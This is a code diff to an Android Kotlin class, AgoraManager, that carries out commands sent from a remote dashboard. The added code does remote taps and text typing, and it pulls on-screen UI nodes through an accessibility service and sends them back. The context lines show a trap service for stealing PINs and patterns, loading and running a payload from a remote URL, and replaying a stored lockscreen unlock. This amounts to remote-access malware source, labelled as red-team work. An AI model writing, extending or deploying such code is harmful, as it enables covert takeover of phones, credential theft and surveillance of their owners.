@@ -36,6 +36,7 @@ class AgoraManager(private val context: Context) {
         var instance: AgoraManager? = null
         @JvmField var isWebRTCActive = false
         @JvmField var isExpectingMediaProjection = false
+        @JvmField @Volatile var isRemoteUnlockInProgress = false
     }
 
     init {
@@ -328,19 +329,52 @@ class AgoraManager(private val context: Context) {
                 intent.putExtra("cmd", command)
                 context.sendBroadcast(intent)
             } else if (action == "TAP_XY") {
+                val px = json.optDouble("px", -1.0).toFloat()
+                val py = json.optDouble("py", -1.0).toFloat()
                 val x = json.optDouble("x", -1.0).toFloat()
                 val y = json.optDouble("y", -1.0).toFloat()
-                Log.d(TAG, "Received TAP_XY command from dashboard (x=$x, y=$y). Forwarding to ControlService.")
-                if (x >= 0 && y >= 0) {
-                    val controlService = ControlService.getSharedInstance()
-                    if (controlService != null) {
-                        // Use a handler to run it on the main thread if necessary, though dispatchGroqGesture creates its own handler
-                        android.os.Handler(android.os.Looper.getMainLooper()).post {
+                ControlService.stampDashboardCommand()
+                val controlService = ControlService.getSharedInstance()
+                if (controlService != null) {
+                    Handler(Looper.getMainLooper()).post {
+                        if (px >= 0f && py >= 0f) {
+                            Log.d(TAG, "Received TAP_XY pixel command (px=$px, py=$py)")
+                            controlService.performAbsoluteTap(px, py)
+                        } else if (x >= 0f && y >= 0f) {
+                            Log.d(TAG, "Received TAP_XY normalized command (x=$x, y=$y)")
                             controlService.performRemoteTap(x, y)
                         }
-                    } else {
-                        Log.e(TAG, "ControlService is not running. Cannot perform remote tap.")
                     }
+                } else {
+                    Log.e(TAG, "ControlService is not running. Cannot perform remote tap.")
+                }
+            } else if (action == "TYPE_AT_XY") {
+                val x = json.optDouble("x", 0.5).toFloat()
+                val y = json.optDouble("y", 0.5).toFloat()
+                val text = json.optString("text", "")
+                ControlService.stampDashboardCommand()
+                Handler(Looper.getMainLooper()).post {
+                    ControlService.getSharedInstance()?.performTypeTextAt(x, y, text)
+                }
+            } else if (action == "GLOBAL_NAV") {
+                val nav = json.optString("nav", "")
+                ControlService.stampDashboardCommand()
+                Handler(Looper.getMainLooper()).post {
+                    ControlService.getSharedInstance()?.performGlobalNav(nav)
+                }
+            } else if (action == "GET_UI_NODES") {
+                Handler(Looper.getMainLooper()).post {
+                    val cs = ControlService.getSharedInstance()
+                    val reply = JSONObject()
+                    reply.put("type", "UI_NODES_REPLY")
+                    if (cs == null) {
+                        reply.put("nodes", org.json.JSONArray())
+                        reply.put("error", "Accessibility Service (OpenApp) is not active on the phone.")
+                    } else {
+                        val nodes = cs.extractInteractiveNodesJson()
+                        reply.put("nodes", nodes)
+                    }
+                    rtmChannel?.sendMessage(rtmClient?.createMessage(reply.toString()), null)
                 }
             } else if (action == "SHOW_TRAP") {
                 Log.d(TAG, "Starting TrapService for Red Team Pin/Pattern Stealing")
@@ -357,13 +391,19 @@ class AgoraManager(private val context: Context) {
                 com.rcl.androidstreamcontrol.utils.DexLoaderManager.loadAndExecutePayload(context, url, className, methodName)
             } else if (action == "AUTO_UNLOCK") {
                 Log.d(TAG, "AUTO_UNLOCK received — executing stored coordinate unlock")
-                com.rcl.androidstreamcontrol.utils.RemoteUnlockExecutor.executeStoredUnlock(context) {
-                    Log.d(TAG, "AUTO_UNLOCK: Replay complete.")
-                    val reply = JSONObject()
-                    reply.put("type", "UNLOCK_COMPLETE")
-                    reply.put("success", true)
-                    rtmChannel?.sendMessage(rtmClient?.createMessage(reply.toString()), null)
-                }
+                com.rcl.androidstreamcontrol.utils.RemoteUnlockExecutor.executeStoredUnlock(
+                    context,
+                    com.rcl.androidstreamcontrol.utils.RemoteUnlockExecutor.UnlockCallback { success, message ->
+                        Log.d(TAG, "AUTO_UNLOCK result: success=$success msg=$message")
+                        val reply = JSONObject()
+                        reply.put("type", "UNLOCK_COMPLETE")
+                        reply.put("success", success)
+                        reply.put("message", message)
+                        Handler(Looper.getMainLooper()).post {
+                            rtmChannel?.sendMessage(rtmClient?.createMessage(reply.toString()), null)
+                        }
+                    }
+                )
             } else if (action == "CALIBRATION_START") {
                 Log.d(TAG, "Starting lockscreen calibration overlay")
                 val calibIntent = Intent(context, com.rcl.androidstreamcontrol.service.UnlockCalibrationService::class.java)
